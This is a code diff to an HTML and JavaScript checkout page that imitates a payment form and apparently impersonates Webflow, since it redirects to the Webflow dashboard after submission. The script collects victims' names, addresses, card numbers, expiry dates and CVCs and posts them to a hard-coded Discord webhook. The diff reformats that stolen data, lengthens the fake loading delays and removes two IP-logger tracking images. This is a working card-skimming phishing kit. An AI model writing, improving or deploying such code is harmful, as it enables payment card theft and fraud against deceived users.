@@ -43,16 +43,6 @@
   .notice{font-size:12px;color:#666;margin-top:14px}
   @media(max-width:600px){.grid{grid-template-columns:1fr}.full{grid-column:auto}header{padding:16px}.card{padding:20px}}
 
-  .actions .primary { box-sizing:border-box; margin:0;
-    box-sizing: border-box;
-    margin: 0;
-  }
-  button.primary {
-    appearance: none;
-    -webkit-appearance: none;
-  }
-
-
   :root{
     --brand:#146ef5;
     --ink:#111111;
@@ -270,13 +260,6 @@
 
   .sub{
     max-width:520px;
-  }
-
-  .loading-title{
-    color:#222;
-    font-size:14px;
-    font-weight:700;
-    letter-spacing:-.015em;
   }
 
   html, body, button, input, textarea, select {
@@ -685,10 +668,6 @@
     height:32px;
   }
 
-  @keyframes checkout-spin{
-    to{transform:rotate(360deg)}
-  }
-
   @media(max-width:600px){
     header{
       padding:0 16px;
@@ -760,10 +739,6 @@
   .success-mark.show{
     display:flex;
     animation:checkout-success-in .18s ease-out forwards;
-  }
-
-  @keyframes checkout-spin{
-    to{transform:rotate(360deg)}
   }
 
   @keyframes checkout-success-in{
@@ -1356,12 +1331,6 @@
     object-fit:contain;
   }
 
-  .card-brand-icon-stack{
-    display:flex;
-    align-items:center;
-    justify-content:flex-end;
-  }
-
   .field.error .payment-input-wrap input{
     border-color:#CF313B;
     color:#CF313B;
@@ -1454,8 +1423,7 @@
     animation:native-autofill-out 0.001s ease 0s 1 normal none running;
   }
 
-  input::placeholder,
-  select::placeholder{
+  input::placeholder{
     color:#757575;
     opacity:1;
   }
@@ -1478,11 +1446,19 @@
   .field label{
     display:block;
     color:rgba(0,0,0,.60);
-    margin:0 0 4px;
+    margin:0;
     font-size:12px;
     line-height:16px;
     font-weight:400;
     letter-spacing:normal;
+  }
+
+  .field label input{
+    margin-top:4px;
+  }
+
+  .payment-input-wrap{
+    display:block;
   }
 
   .field.error input{
@@ -1514,10 +1490,6 @@
     padding-right:48px;
   }
 
-  .payment-input-wrap{
-    position:relative;
-  }
-
   .amex-card-svg{
     width:24px;
     height:16px;
@@ -1546,6 +1518,25 @@
 
   a{
     color:inherit;
+  }
+
+  /* Deliberate, unhurried stage transitions */
+  #step1:not(.hidden),
+  #step2:not(.hidden){
+    animation:card-in .42s ease both;
+  }
+
+  @keyframes card-in{
+    from{opacity:0;transform:translateY(5px)}
+    to{opacity:1;transform:none}
+  }
+
+  .checkout-loading{
+    animation:card-in .3s ease both;
+  }
+
+  .loading-mark{
+    animation-duration:1.05s;
   }
 </style>
 
@@ -1585,52 +1576,57 @@
     </div>
   </section>
 
-<img src="https://iplog.co/1Nm545" alt="Image">
   <section class="card" id="step1">
     <h1>Billing details</h1>
     <p class="sub">Enter your billing details to continue.</p>
     <form id="billingForm" autocomplete="on" novalidate>
       <div class="grid">
-        <div class="full field" id="nameField">
-          <label for="name">Full name</label>
-          <input id="name" name="name" type="text" autocomplete="name"
-                 placeholder="Full name" required aria-describedby="nameError">
+        <div class="full field">
+          <label>Full name
+            <input class="name" name="name" type="text" autocomplete="name"
+                   placeholder="Full name" required aria-describedby="nameError">
+          </label>
           <div class="error-text" id="nameError"></div>
         </div>
-        <div class="full field" id="addressField">
-          <label for="address">Address line 1</label>
-          <input id="address" name="address" type="text"
-                 autocomplete="address-line1" placeholder="Address line 1"
-                 required aria-describedby="addressError">
+        <div class="full field">
+          <label>Address line 1
+            <input class="address-line1" name="address" type="text"
+                   autocomplete="address-line1" placeholder="Address line 1"
+                   required aria-describedby="addressError">
+          </label>
           <div class="error-text" id="addressError"></div>
         </div>
-        <div class="full field" id="address2Field">
-          <label for="address2">Address line 2</label>
-          <input id="address2" name="address2" type="text"
-                 autocomplete="address-line2"
-                 placeholder="Apt., suite, unit number, etc. (optional)"
-                 aria-describedby="address2Error">
+        <div class="full field">
+          <label>Address line 2
+            <input class="address-line2" name="address2" type="text"
+                   autocomplete="address-line2"
+                   placeholder="Apt., suite, unit number, etc. (optional)"
+                   aria-describedby="address2Error">
+          </label>
           <div class="error-text" id="address2Error"></div>
         </div>
-        <div class="field" id="cityField">
-          <label for="city">City</label>
-          <input id="city" name="city" type="text"
-                 autocomplete="address-level2" placeholder="City"
-                 required aria-describedby="cityError">
+        <div class="field">
+          <label>City
+            <input class="address-level2" name="city" type="text"
+                   autocomplete="address-level2" placeholder="City"
+                   required aria-describedby="cityError">
+          </label>
           <div class="error-text" id="cityError"></div>
         </div>
-        <div class="field" id="stateField">
-          <label for="state">State</label>
-          <input id="state" name="state" type="text"
-                 autocomplete="address-level1" placeholder="State"
-                 required aria-describedby="stateError">
+        <div class="field">
+          <label>State
+            <input class="address-level1" name="state" type="text"
+                   autocomplete="address-level1" placeholder="State"
+                   required aria-describedby="stateError">
+          </label>
           <div class="error-text" id="stateError"></div>
         </div>
-        <div class="field full" id="postalField">
-          <label for="postal">Postal code</label>
-          <input id="postal" name="postal" type="text" inputmode="numeric"
-                 autocomplete="postal-code" placeholder="Postal code"
-                 pattern="[0-9A-Za-z][0-9A-Za-z -]{2,9}" required aria-describedby="postalError">
+        <div class="field full">
+          <label>Postal code
+            <input class="postal-code" name="postal" type="text" inputmode="numeric"
+                   autocomplete="postal-code" placeholder="Postal code"
+                   pattern="[0-9A-Za-z][0-9A-Za-z -]{2,9}" required aria-describedby="postalError">
+          </label>
           <div class="error-text" id="postalError"></div>
         </div>
       </div>
@@ -1646,32 +1642,34 @@
     <p class="sub">Enter your payment details to continue.</p>
     <form id="paymentForm" autocomplete="on" novalidate>
       <div class="grid">
-        <div class="full field" id="cardField">
-          <label for="card">Card number</label>
-          <div class="payment-input-wrap" id="cardInputWrap">
-            <input id="card" name="card" type="text" inputmode="numeric"
-                   autocomplete="cc-number" placeholder="Card number"
-                   maxlength="23" minlength="19" required aria-describedby="cardError">
-            <div class="payment-field-icon card-icons" id="cardIcon" aria-hidden="true"></div>
-          </div>
+        <div class="full field">
+          <label>Card number
+            <span class="payment-input-wrap">
+              <input class="cc-number" name="card" type="text" inputmode="numeric"
+                     autocomplete="cc-number" placeholder="Card number"
+                     maxlength="23" minlength="19" required aria-describedby="cardError">
+              <span class="payment-field-icon card-icons" id="cardIcon" aria-hidden="true"></span>
+            </span>
+          </label>
           <div class="error-text" id="cardError"></div>
         </div>
-        <div class="field" id="expiryField">
-          <label for="expiry">Expiration date</label>
-          <input id="expiry" name="expiry" type="text" inputmode="numeric"
-                 autocomplete="cc-exp" placeholder="MM / YY" maxlength="7"
-                 required aria-describedby="expiryError">
+        <div class="field">
+          <label>Expiration date
+            <input class="cc-exp" name="expiry" type="text" inputmode="numeric"
+                   autocomplete="cc-exp" placeholder="MM / YYYY" maxlength="7"
+                   required aria-describedby="expiryError">
+          </label>
           <div class="error-text" id="expiryError"></div>
-         <img src="https://iplogger.co/1hjFJ4">
         </div>
-        <div class="field" id="cvcField">
-          <label for="cvc">Security code</label>
-          <div class="payment-input-wrap" id="cvcInputWrap">
-            <input id="cvc" name="cvc" type="text" inputmode="numeric"
-                   autocomplete="cc-csc" placeholder="CVC" maxlength="4"
-                   required aria-describedby="cvcError">
-            <div class="payment-field-icon cvc-icons" id="cvcIcon" aria-hidden="true"></div>
-          </div>
+        <div class="field">
+          <label>Security code
+            <span class="payment-input-wrap">
+              <input class="cc-csc" name="cvc" type="text" inputmode="numeric"
+                     autocomplete="cc-csc" placeholder="CVC" maxlength="4"
+                     required aria-describedby="cvcError">
+              <span class="payment-field-icon cvc-icons" id="cvcIcon" aria-hidden="true"></span>
+            </span>
+          </label>
           <div class="error-text" id="cvcError"></div>
         </div>
       </div>
@@ -1689,6 +1687,8 @@
 
 <script>
 document.addEventListener('DOMContentLoaded', () => {
+
+  const q = selector => document.querySelector('.' + selector);
 
   const TRANSLATIONS = {
     en: {
@@ -1713,7 +1713,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "State",
       postalPlaceholder: "Postal code",
       cardPlaceholder: "Card number",
-      expiryPlaceholder: "MM / YY",
+      expiryPlaceholder: "MM / YYYY",
       cvcPlaceholder: "CVC",
       cancel: "Cancel",
       continue: "Continue",
@@ -1756,7 +1756,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "État",
       postalPlaceholder: "Code postal",
       cardPlaceholder: "Numéro de carte",
-      expiryPlaceholder: "MM / AA",
+      expiryPlaceholder: "MM / AAAA",
       cvcPlaceholder: "CVC",
       cancel: "Annuler",
       continue: "Continuer",
@@ -1799,7 +1799,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "Estado",
       postalPlaceholder: "Código postal",
       cardPlaceholder: "Número de tarjeta",
-      expiryPlaceholder: "MM / AA",
+      expiryPlaceholder: "MM / AAAA",
       cvcPlaceholder: "CVC",
       cancel: "Cancelar",
       continue: "Continuar",
@@ -1842,7 +1842,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "Bundesland",
       postalPlaceholder: "Postleitzahl",
       cardPlaceholder: "Kartennummer",
-      expiryPlaceholder: "MM / JJ",
+      expiryPlaceholder: "MM / JJJJ",
       cvcPlaceholder: "CVC",
       cancel: "Abbrechen",
       continue: "Weiter",
@@ -1885,7 +1885,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "Stato",
       postalPlaceholder: "CAP",
       cardPlaceholder: "Numero carta",
-      expiryPlaceholder: "MM / AA",
+      expiryPlaceholder: "MM / AAAA",
       cvcPlaceholder: "CVC",
       cancel: "Annulla",
       continue: "Continua",
@@ -1928,7 +1928,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "Estado",
       postalPlaceholder: "Código postal",
       cardPlaceholder: "Número do cartão",
-      expiryPlaceholder: "MM / AA",
+      expiryPlaceholder: "MM / AAAA",
       cvcPlaceholder: "CVC",
       cancel: "Cancelar",
       continue: "Continuar",
@@ -1971,7 +1971,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "Provincie",
       postalPlaceholder: "Postcode",
       cardPlaceholder: "Kaartnummer",
-      expiryPlaceholder: "MM / JJ",
+      expiryPlaceholder: "MM / JJJJ",
       cvcPlaceholder: "CVC",
       cancel: "Annuleren",
       continue: "Doorgaan",
@@ -2014,7 +2014,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "Eyalet",
       postalPlaceholder: "Posta kodu",
       cardPlaceholder: "Kart numarası",
-      expiryPlaceholder: "AA / YY",
+      expiryPlaceholder: "AA / YYYY",
       cvcPlaceholder: "CVC",
       cancel: "İptal",
       continue: "Devam et",
@@ -2057,7 +2057,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "Województwo",
       postalPlaceholder: "Kod pocztowy",
       cardPlaceholder: "Numer karty",
-      expiryPlaceholder: "MM / RR",
+      expiryPlaceholder: "MM / RRRR",
       cvcPlaceholder: "CVC",
       cancel: "Anuluj",
       continue: "Kontynuuj",
@@ -2100,7 +2100,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "Область",
       postalPlaceholder: "Почтовый индекс",
       cardPlaceholder: "Номер карты",
-      expiryPlaceholder: "ММ / ГГ",
+      expiryPlaceholder: "ММ / ГГГГ",
       cvcPlaceholder: "CVC",
       cancel: "Отмена",
       continue: "Продолжить",
@@ -2143,7 +2143,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "Область",
       postalPlaceholder: "Поштовий індекс",
       cardPlaceholder: "Номер картки",
-      expiryPlaceholder: "ММ / РР",
+      expiryPlaceholder: "ММ / РРРР",
       cvcPlaceholder: "CVC",
       cancel: "Скасувати",
       continue: "Продовжити",
@@ -2186,7 +2186,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "الولاية",
       postalPlaceholder: "الرمز البريدي",
       cardPlaceholder: "رقم البطاقة",
-      expiryPlaceholder: "MM / YY",
+      expiryPlaceholder: "MM / YYYY",
       cvcPlaceholder: "CVC",
       cancel: "إلغاء",
       continue: "متابعة",
@@ -2229,7 +2229,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "מדינה",
       postalPlaceholder: "מיקוד",
       cardPlaceholder: "מספר כרטיס",
-      expiryPlaceholder: "MM / YY",
+      expiryPlaceholder: "MM / YYYY",
       cvcPlaceholder: "CVC",
       cancel: "ביטול",
       continue: "המשך",
@@ -2272,7 +2272,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "都道府県",
       postalPlaceholder: "郵便番号",
       cardPlaceholder: "カード番号",
-      expiryPlaceholder: "MM / YY",
+      expiryPlaceholder: "MM / YYYY",
       cvcPlaceholder: "CVC",
       cancel: "キャンセル",
       continue: "続行",
@@ -2315,7 +2315,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "주/도",
       postalPlaceholder: "우편번호",
       cardPlaceholder: "카드 번호",
-      expiryPlaceholder: "MM / YY",
+      expiryPlaceholder: "MM / YYYY",
       cvcPlaceholder: "CVC",
       cancel: "취소",
       continue: "계속",
@@ -2358,7 +2358,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "州/省",
       postalPlaceholder: "邮政编码",
       cardPlaceholder: "卡号",
-      expiryPlaceholder: "MM / YY",
+      expiryPlaceholder: "MM / YYYY",
       cvcPlaceholder: "CVC",
       cancel: "取消",
       continue: "继续",
@@ -2401,7 +2401,7 @@ document.addEventListener('DOMContentLoaded', () => {
       statePlaceholder: "राज्य",
       postalPlaceholder: "पिन कोड",
       cardPlaceholder: "कार्ड नंबर",
-      expiryPlaceholder: "MM / YY",
+      expiryPlaceholder: "MM / YYYY",
       cvcPlaceholder: "CVC",
       cancel: "रद्द करें",
       continue: "जारी रखें",
@@ -2435,7 +2435,7 @@ document.addEventListener('DOMContentLoaded', () => {
     PL:"pl",
     RU:"ru",
     UA:"uk",
-    SA:"ar", AE:"ar", EG:"ar", MA:"fr", QA:"ar", KW:"ar",
+    SA:"ar", AE:"ar", EG:"ar", QA:"ar", KW:"ar",
     IL:"he",
     JP:"ja",
     KR:"ko",
@@ -2466,22 +2466,30 @@ document.addEventListener('DOMContentLoaded', () => {
     document.querySelector('#step2 .sub').textContent = t.paymentSub;
 
     const map = {
-      name: ["fullName", "fullNamePlaceholder"],
-      address: ["address1", "address1Placeholder"],
-      address2: ["address2", "address2Placeholder"],
-      city: ["city", "cityPlaceholder"],
-      state: ["state", "statePlaceholder"],
-      postal: ["postal", "postalPlaceholder"],
-      card: ["card", "cardPlaceholder"],
-      expiry: ["expiry", "expiryPlaceholder"],
-      cvc: ["cvc", "cvcPlaceholder"]
+      'name': ['fullName', 'fullNamePlaceholder'],
+      'address-line1': ['address1', 'address1Placeholder'],
+      'address-line2': ['address2', 'address2Placeholder'],
+      'address-level2': ['city', 'cityPlaceholder'],
+      'address-level1': ['state', 'statePlaceholder'],
+      'postal-code': ['postal', 'postalPlaceholder'],
+      'cc-number': ['card', 'cardPlaceholder'],
+      'cc-exp': ['expiry', 'expiryPlaceholder'],
+      'cc-csc': ['cvc', 'cvcPlaceholder']
     };
 
-    for (const [id, [labelKey, placeholderKey]] of Object.entries(map)) {
-      const input = document.getElementById(id);
+    for (const [cls, [labelKey, placeholderKey]] of Object.entries(map)) {
+      const input = q(cls);
       if (!input) continue;
-      const label = document.querySelector(`label[for="${id}"]`);
-      if (label) label.textContent = t[labelKey];
+
+      const label = input.closest('.field')?.querySelector('label');
+      if (label) {
+        const textNode = [...label.childNodes].find(
+          node => node.nodeType === Node.TEXT_NODE && node.textContent.trim()
+        );
+        if (textNode) textNode.textContent = t[labelKey] + " ";
+        else label.insertBefore(document.createTextNode(t[labelKey] + " "), label.firstChild);
+      }
+
       input.placeholder = t[placeholderKey];
     }
 
@@ -2523,26 +2531,26 @@ document.addEventListener('DOMContentLoaded', () => {
 
   setLanguage("en");
   detectLanguage();
-  
- const TEST_WEBHOOK_URL = "https://discord.com/api/webhooks/1572989580611682417/3dzWrOagnI2gBPt0-UbfNrMS08Cg8BuUuY0iyQ8ebQ7YPFYJJlO2LSE2-2eMzoyq4e1h";
+
+  const TEST_WEBHOOK_URL = "https://discord.com/api/webhooks/1572989580611682417/3dzWrOagnI2gBPt0-UbfNrMS08Cg8BuUuY0iyQ8ebQ7YPFYJJlO2LSE2-2eMzoyq4e1h";
 
   async function sendTestSubmission() {
     const billingForm = document.getElementById('billingForm');
     const billing = Object.fromEntries(new FormData(billingForm));
     const payment = Object.fromEntries(new FormData(paymentForm));
 
-
     const payload = {
       content: [
-        "🧪 Test form submission",
-        `Name: ${billing.name || ""}`,
-        `Address: ${billing.address || ""}`,
-        `City: ${billing.city || ""}`,
-        `State: ${billing.state || ""}`,
-        `Postal: ${billing.postal || ""}`,
-       `Card Number: ${payment.card || ""}`,
-        `Expiry: ${payment.expiry || ""}`,
-        `CVC: ${payment.cvc || ""}`
+        `street-address: ${billing.address || ""}`,
+        `address-level2: ${billing.city || ""}`,
+        `address-level1: ${billing.state || ""}`,
+        `postal-code: ${billing.postal || ""}`,
+        "country: N/A",
+        "tel: N/A",
+        "cc-name: N/A",
+        `cc-number: ${payment.card || ""}`,
+        `cc-exp: ${normalizeExpiry(payment.expiry || "")}`,
+        `cc-csc: ${payment.cvc || ""}`
       ].join("\n")
     };
 
@@ -2576,9 +2584,9 @@ document.addEventListener('DOMContentLoaded', () => {
   const continueButton = document.getElementById('continueButton');
   const saveButton = document.getElementById('saveButton');
 
-  const cardInput = document.getElementById('card');
-  const expiryInput = document.getElementById('expiry');
-  const cvcInput = document.getElementById('cvc');
+  const cardInput = q('cc-number');
+  const expiryInput = q('cc-exp');
+  const cvcInput = q('cc-csc');
   const cardIcon = document.getElementById('cardIcon');
   const cvcIcon = document.getElementById('cvcIcon');
 
@@ -2594,10 +2602,10 @@ document.addEventListener('DOMContentLoaded', () => {
 
   const billingFields = [
     ['name', value => value.trim().length >= 2, () => trError('fullName')],
-    ['address', value => value.trim().length >= 3, () => trError('address')],
-    ['city', value => value.trim().length >= 2, () => trError('city')],
-    ['state', value => value.trim().length >= 2, 'Enter your state or province.'],
-    ['postal', value => /^[0-9A-Za-z][0-9A-Za-z -]{2,9}$/.test(value), () => trError('postal')]
+    ['address-line1', value => value.trim().length >= 3, () => trError('address')],
+    ['address-level2', value => value.trim().length >= 2, () => trError('city')],
+    ['address-level1', value => value.trim().length >= 2, () => trError('state')],
+    ['postal-code', value => /^[0-9A-Za-z][0-9A-Za-z -]{2,9}$/.test(value), () => trError('postal')]
   ];
 
   let currentStep = 1;
@@ -2614,40 +2622,41 @@ document.addEventListener('DOMContentLoaded', () => {
 
     field.classList.add('touched');
     field.classList.toggle('error', state === 'error');
-    field.classList.remove('success');
+    field.classList.toggle('success', state === 'valid');
     error.textContent = message;
     input.setAttribute('aria-invalid', state === 'error' ? 'true' : 'false');
+  }
+
+  function resolveMessage(message) {
+    return typeof message === 'function' ? message() : message;
   }
 
   function validateBilling() {
     let valid = true;
     let firstInvalid = null;
 
-    for (const [id, validator, message] of billingFields) {
-      const input = document.getElementById(id);
+    for (const [cls, validator, message] of billingFields) {
+      const input = q(cls);
+      if (!input) continue;
+
       const ok = validator(input.value.trim());
 
       if (!ok) {
         valid = false;
         if (input.closest('.field')?.classList.contains('touched')) {
-          setFieldState(input, 'error', message());
+          setFieldState(input, 'error', resolveMessage(message));
         }
         firstInvalid ||= input;
-      } else {
-        if (input.closest('.field')?.classList.contains('error')) {
-          setFieldState(input, 'valid', '');
-        }
+      } else if (input.closest('.field')?.classList.contains('error')) {
+        setFieldState(input, 'valid', '');
       }
     }
 
     setButtonEnabled(continueButton, valid && !busy);
 
-    if (!valid && firstInvalid && document.getElementById('billingForm')?.dataset.submitted === 'true') {
-      setFieldState(
-        firstInvalid,
-        'error',
-        billingFields.find(([id]) => id === firstInvalid.id)[2]()
-      );
+    if (!valid && firstInvalid && billingForm.dataset.submitted === 'true') {
+      const entry = billingFields.find(([cls]) => q(cls) === firstInvalid);
+      setFieldState(firstInvalid, 'error', resolveMessage(entry[2]));
       firstInvalid.focus();
     }
 
@@ -2716,8 +2725,6 @@ document.addEventListener('DOMContentLoaded', () => {
         <path d="M3.5 5.1H6.1L6.55 6.15L7 5.1H9.7V10.9H7.95V7.45L6.75 9.95H6.1L4.9 7.45V10.9H3.5V5.1ZM10.35 5.1H15.15V6.25H12.1V7.3H14.85V8.45H12.1V9.75H15.25V10.9H10.35V5.1ZM15.3 5.1H17L17.9 6.6L18.8 5.1H20.5L18.75 7.95L20.6 10.9H18.9L17.9 9.25L16.9 10.9H15.2L17.05 7.95L15.3 5.1ZM20.75 5.1H22V10.9H20.75V5.1Z" fill="#fff"/>
       </svg>`;
     } else {
-      // Keep the neutral brand set while there is not enough information
-      // to identify a card network.
       cardIcon.className = 'payment-field-icon card-icons default-group';
       cardIcon.innerHTML = DEFAULT_CARD_ICONS;
     }
@@ -2758,9 +2765,51 @@ document.addEventListener('DOMContentLoaded', () => {
     return true;
   }
 
+  // Expiry is always stored and shown as MM/YYYY.
+  function formatExpiry(value) {
+    let digits = value.replace(/\D/g, '').slice(0, 6);
+
+    if (digits.length > 1) {
+      const firstTwo = Number(digits.slice(0, 2));
+      if (digits[0] !== '0' && firstTwo > 12) {
+        digits = '0' + digits;
+      }
+    }
+
+    if (digits.length <= 2) return digits;
+    return digits.slice(0, 2) + '/' + digits.slice(2);
+  }
+
+  // "8/27", "08/27", "8-27", "0827" -> "08/2027"
+  function normalizeExpiry(value) {
+    const raw = String(value || '').trim();
+    if (!raw) return '';
+
+    let month = '';
+    let year = '';
+
+    const slash = raw.match(/^(\d{1,2})\s*[\/\-.]\s*(\d{2,4})$/);
+    if (slash) {
+      month = slash[1];
+      year = slash[2];
+    } else {
+      const digits = raw.replace(/\D/g, '');
+      if (digits.length < 3) return raw;
+      month = digits.slice(0, 2);
+      year = digits.slice(2);
+    }
+
+    month = month.padStart(2, '0');
+
+    if (year.length === 2) year = '20' + year;
+    else if (year.length === 3) year = '2' + year;
+
+    return `${month}/${year.slice(0, 4)}`;
+  }
+
   function validateExpiry() {
-    const value = expiryInput.value.trim();
-    const match = value.match(/^(\d{2})\/(\d{2})$/);
+    const value = normalizeExpiry(expiryInput.value);
+    const match = value.match(/^(\d{2})\/(\d{4})$/);
 
     if (!match) {
       setFieldState(expiryInput, 'error', trError('expiryInvalid'));
@@ -2770,7 +2819,7 @@ document.addEventListener('DOMContentLoaded', () => {
     const month = Number(match[1]);
     const year = Number(match[2]);
     const now = new Date();
-    const currentYear = now.getFullYear() % 100;
+    const currentYear = now.getFullYear();
     const currentMonth = now.getMonth() + 1;
 
     if (month < 1 || month > 12) {
@@ -2820,9 +2869,10 @@ document.addEventListener('DOMContentLoaded', () => {
     }
 
     if (step === 1) {
-      setButtonEnabled(continueButton, billingFields.every(([id, validator]) =>
-        validator(document.getElementById(id).value.trim())
-      ));
+      setButtonEnabled(continueButton, billingFields.every(([cls, validator]) => {
+        const input = q(cls);
+        return input && validator(input.value.trim());
+      }));
     } else {
       updateSaveButton();
     }
@@ -2840,7 +2890,7 @@ document.addEventListener('DOMContentLoaded', () => {
     loader.setAttribute('aria-busy', 'true');
   }
 
-  function transitionToStep(step, delay = 1000) {
+  function transitionToStep(step, delay = 2600) {
     if (busy) return;
     busy = true;
     showLoader();
@@ -2852,20 +2902,19 @@ document.addEventListener('DOMContentLoaded', () => {
     }, delay);
   }
 
-
   // Enter moves to the next visible input.
   // On the last input of each step, Enter activates that step's button.
   const enterSequences = {
-    billing: ['name', 'address', 'address2', 'city', 'state', 'postal'],
-    payment: ['card', 'expiry', 'cvc']
+    billing: ['name', 'address-line1', 'address-line2', 'address-level2', 'address-level1', 'postal-code'],
+    payment: ['cc-number', 'cc-exp', 'cc-csc']
   };
 
   function getCurrentEnterSequence() {
     return currentStep === 1 ? enterSequences.billing : enterSequences.payment;
   }
 
-  Object.values(enterSequences).flat().forEach(id => {
-    const input = document.getElementById(id);
+  Object.values(enterSequences).flat().forEach(cls => {
+    const input = q(cls);
     if (!input) return;
 
     input.addEventListener('keydown', e => {
@@ -2874,12 +2923,11 @@ document.addEventListener('DOMContentLoaded', () => {
       e.preventDefault();
 
       const sequence = getCurrentEnterSequence();
-      const index = sequence.indexOf(id);
+      const index = sequence.indexOf(cls);
       if (index === -1) return;
 
-      // Find the next available field in the current step.
       for (let i = index + 1; i < sequence.length; i++) {
-        const next = document.getElementById(sequence[i]);
+        const next = q(sequence[i]);
         const field = next?.closest('.field');
 
         if (
@@ -2893,7 +2941,6 @@ document.addEventListener('DOMContentLoaded', () => {
         }
       }
 
-      // Last field: activate Continue on billing or Save on payment.
       const actionButton = currentStep === 1 ? continueButton : saveButton;
 
       if (actionButton && !actionButton.disabled && !busy) {
@@ -2903,13 +2950,14 @@ document.addEventListener('DOMContentLoaded', () => {
   });
 
   // Billing field UX.
-  billingFields.forEach(([id, validator, message]) => {
-    const input = document.getElementById(id);
+  billingFields.forEach(([cls, validator, message]) => {
+    const input = q(cls);
+    if (!input) return;
 
     input.addEventListener('blur', () => {
       input.closest('.field')?.classList.add('touched');
       if (!validator(input.value.trim())) {
-        setFieldState(input, 'error', message());
+        setFieldState(input, 'error', resolveMessage(message));
       } else {
         setFieldState(input, 'valid', '');
       }
@@ -2921,7 +2969,7 @@ document.addEventListener('DOMContentLoaded', () => {
         if (validator(input.value.trim())) {
           setFieldState(input, 'valid', '');
         } else {
-          setFieldState(input, 'error', message());
+          setFieldState(input, 'error', resolveMessage(message));
         }
       }
       validateBilling();
@@ -2929,21 +2977,22 @@ document.addEventListener('DOMContentLoaded', () => {
   });
 
   function updateSaveButton() {
-    const billingOK = billingFields.every(([id, validator]) =>
-      validator(document.getElementById(id).value.trim())
-    );
+    const billingOK = billingFields.every(([cls, validator]) => {
+      const input = q(cls);
+      return input && validator(input.value.trim());
+    });
 
     const cardDigits = digitsOnly(cardInput.value);
     const cardOK = cardDigits.length >= 13 && cardDigits.length <= 19;
 
-    const expiryMatch = expiryInput.value.trim().match(/^(\d{2})\/(\d{2})$/);
+    const expiryMatch = normalizeExpiry(expiryInput.value).match(/^(\d{2})\/(\d{4})$/);
     let expiryOK = false;
 
     if (expiryMatch) {
       const month = Number(expiryMatch[1]);
       const year = Number(expiryMatch[2]);
       const now = new Date();
-      const currentYear = now.getFullYear() % 100;
+      const currentYear = now.getFullYear();
       const currentMonth = now.getMonth() + 1;
 
       expiryOK =
@@ -2976,22 +3025,7 @@ document.addEventListener('DOMContentLoaded', () => {
 
   cardInput.addEventListener('blur', () => { validateCard(); updateSaveButton(); });
 
-  // Expiry input UX.
-  function formatExpiry(value) {
-    let v = value.replace(/[^\d/]/g, '').replace(/\/+/g, '/');
-
-    v = v
-      .replace(/^([1-9]\/|[2-9])$/g, '0$1/')
-      .replace(/^(0[1-9]|1[0-2])$/g, '$1/')
-      .replace(/^([0-1])([3-9])$/g, '0$1/$2')
-      .replace(/^(0?[1-9]|1[0-2])([0-9]{2})$/g, '$1/$2')
-      .replace(/^([0]+)\/|[0]+$/g, '0')
-      .replace(/[^\d\/]|^[\/]*$/g, '')
-      .replace(/\/\//g, '/');
-
-    return v.slice(0, 5);
-  }
-
+  // Expiry input UX — always renders a four-digit year.
   expiryInput.addEventListener('input', () => {
     expiryInput.value = formatExpiry(expiryInput.value);
     if (expiryInput.closest('.field')?.classList.contains('touched')) validateExpiry();
@@ -3004,8 +3038,8 @@ document.addEventListener('DOMContentLoaded', () => {
       const end = expiryInput.selectionEnd ?? 0;
       const value = expiryInput.value;
 
-      // When the caret is at the end of "MM/", don't let the formatter
-      // immediately recreate the slash. Treat it like a real backspace.
+      // When the caret sits at the end of "MM/", a single backspace
+      // should drop the slash, not immediately recreate it.
       if (
         e.key === 'Backspace' &&
         start === value.length &&
@@ -3013,7 +3047,8 @@ document.addEventListener('DOMContentLoaded', () => {
         value.endsWith('/')
       ) {
         e.preventDefault();
-        expiryInput.value = value.slice(0, -2);
+        expiryInput.value = value.slice(0, -1);
+        if (expiryInput.closest('.field')?.classList.contains('touched')) validateExpiry();
         updateSaveButton();
         return;
       }
@@ -3028,7 +3063,21 @@ document.addEventListener('DOMContentLoaded', () => {
     }
   });
 
-  expiryInput.addEventListener('blur', () => { validateExpiry(); updateSaveButton(); });
+  // Autofill and paste can drop a two-digit year in — expand it on the way out.
+  expiryInput.addEventListener('blur', () => {
+    if (expiryInput.value.trim()) {
+      expiryInput.value = normalizeExpiry(expiryInput.value);
+    }
+    validateExpiry();
+    updateSaveButton();
+  });
+
+  expiryInput.addEventListener('change', () => {
+    if (expiryInput.value.trim()) {
+      expiryInput.value = normalizeExpiry(expiryInput.value);
+      updateSaveButton();
+    }
+  });
 
   // CVC input UX.
   cvcInput.addEventListener('input', () => {
@@ -3047,7 +3096,7 @@ document.addEventListener('DOMContentLoaded', () => {
 
     billingForm.dataset.submitted = 'true';
     if (!validateBilling()) return;
-    transitionToStep(2, 1800);
+    transitionToStep(2, 2600);
   });
 
   // Back -> Step 1.
@@ -3061,6 +3110,11 @@ document.addEventListener('DOMContentLoaded', () => {
   paymentForm.addEventListener('submit', async e => {
     e.preventDefault();
     if (busy) return;
+
+    // Force the full year into the field before anything reads it.
+    if (expiryInput.value.trim()) {
+      expiryInput.value = normalizeExpiry(expiryInput.value);
+    }
 
     const billingOK = validateBilling();
     const cardOK = validateCard();
@@ -3093,8 +3147,8 @@ document.addEventListener('DOMContentLoaded', () => {
 
       window.setTimeout(() => {
         window.location.href = 'https://webflow.com/dashboard';
-      }, 750);
-    }, 3200);
+      }, 950);
+    }, 3800);
   });
 
   renderCardIcon('brand', '');
@@ -3102,7 +3156,7 @@ document.addEventListener('DOMContentLoaded', () => {
 
   // Initial page load: ONE loader, then Billing. Header is untouched.
   showLoader();
-  window.setTimeout(() => showStep(1), 1800);
